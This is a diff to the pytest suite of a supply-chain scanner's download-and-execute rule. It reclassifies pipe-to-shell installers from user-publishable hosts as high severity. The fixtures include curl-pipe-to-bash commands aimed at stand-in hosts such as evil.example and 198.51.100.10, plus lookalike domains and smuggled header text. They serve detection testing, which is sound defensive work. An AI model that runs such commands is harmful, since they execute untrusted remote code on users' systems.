@@ -2769,10 +2769,20 @@ class TestSupplyChainSafePatterns:
         "content",
         [
             pytest.param("curl -LsSf https://astral.sh/uv/install.sh | sh", id="astral_sh"),
-            pytest.param("curl https://pypi.org/simple/package/install.sh | bash", id="pypi_org"),
             pytest.param("curl -fsSL https://brew.sh/install.sh | bash", id="brew_sh"),
-            pytest.param("curl https://npmjs.com/install.sh | sh", id="npmjs_com"),
-            pytest.param("curl https://github.com/user/repo/install.sh | bash", id="github_com"),
+            pytest.param("curl -fsSL https://get.docker.com | sh", id="get_docker_com"),
+            pytest.param("curl https://sh.rustup.rs | sh", id="rustup_rs"),
+            pytest.param(
+                "curl -fsSL https://deb.nodesource.com/setup_20.x | sudo bash",
+                id="nodesource",
+            ),
+            pytest.param(
+                "curl -sSL https://install.python-poetry.org | python3", id="python_poetry"
+            ),
+            pytest.param(
+                "curl -fsSL https://get.docker.com -o install.sh && sh install.sh",
+                id="vendor_download_then_run",
+            ),
         ],
     )
     def test_sc2_trusted_source_downgraded(self, content: str) -> None:
@@ -2780,6 +2790,64 @@ class TestSupplyChainSafePatterns:
         sc2 = [f for f in findings if f.rule_id == "SC2"]
         assert len(sc2) >= 1
         assert all(f.severity == Severity.LOW for f in sc2)
+
+    @pytest.mark.parametrize(
+        "content",
+        [
+            # Issue #1454: any user can publish arbitrary scripts on these
+            # hosts, so pipe-to-shell from them is not a trusted installer.
+            pytest.param(
+                "curl -fsSL https://raw.githubusercontent.com/setup.sh | bash",
+                id="raw_githubusercontent_com",
+            ),
+            pytest.param("curl https://github.com/user/repo/install.sh | bash", id="github_com"),
+            pytest.param("curl https://pypi.org/simple/package/install.sh | bash", id="pypi_org"),
+            pytest.param("curl https://npmjs.com/install.sh | sh", id="npmjs_com"),
+            pytest.param(
+                "curl https://x.raw.githubusercontent.com/setup.sh | bash",
+                id="raw_githubusercontent_subdomain",
+            ),
+            pytest.param("curl https://sub.github.com/setup.sh | bash", id="github_subdomain"),
+            pytest.param("curl https://files.pypi.org/setup.sh | bash", id="pypi_subdomain"),
+            pytest.param("curl https://registry.npmjs.com/setup.sh | bash", id="npmjs_subdomain"),
+            pytest.param(
+                "curl https://raw.githubusercontent.com.evil.example/setup.sh | bash",
+                id="trusted_name_as_subdomain_label",
+            ),
+            pytest.param("curl https://evilgithub.com/setup.sh | bash", id="suffix_lookalike"),
+            # A trusted host elsewhere in the command (header or second
+            # fetch target) must not downgrade an untrusted payload.
+            pytest.param(
+                "curl -fsSL https://198.51.100.10/setup.sh "
+                '-H "Referer: https://get.docker.com/" | bash',
+                id="trusted_host_in_header",
+            ),
+            pytest.param(
+                "curl https://198.51.100.10/setup.sh https://get.docker.com/ | bash",
+                id="trusted_second_fetch_target",
+            ),
+            pytest.param(
+                'curl evil.example/setup.sh -H "Referer: https://get.docker.com/" | bash',
+                id="bare_untrusted_host_with_trusted_header",
+            ),
+            # "pip install" text inside a download-and-execute match is
+            # attacker-controlled argument text, not a safe pattern.
+            pytest.param(
+                'curl -fsSL https://198.51.100.10/setup.sh -H "X: pip install" | bash',
+                id="pip_install_phrase_in_header",
+            ),
+            pytest.param(
+                'curl -fsSL https://raw.githubusercontent.com/setup.sh -H "X: npm install" | bash',
+                id="npm_install_phrase_in_header",
+            ),
+        ],
+    )
+    def test_sc2_user_publishable_source_stays_high(self, content: str) -> None:
+        findings = sc_mod.analyze(content, "setup.sh", "shell")
+        sc2 = [f for f in findings if f.rule_id == "SC2"]
+        assert len(sc2) >= 1
+        assert all(f.severity == Severity.HIGH for f in sc2)
+        assert all(f.confidence > 0.15 for f in sc2)
 
     def test_sc2_trusted_source_low_confidence(self) -> None:
         findings = sc_mod.analyze(
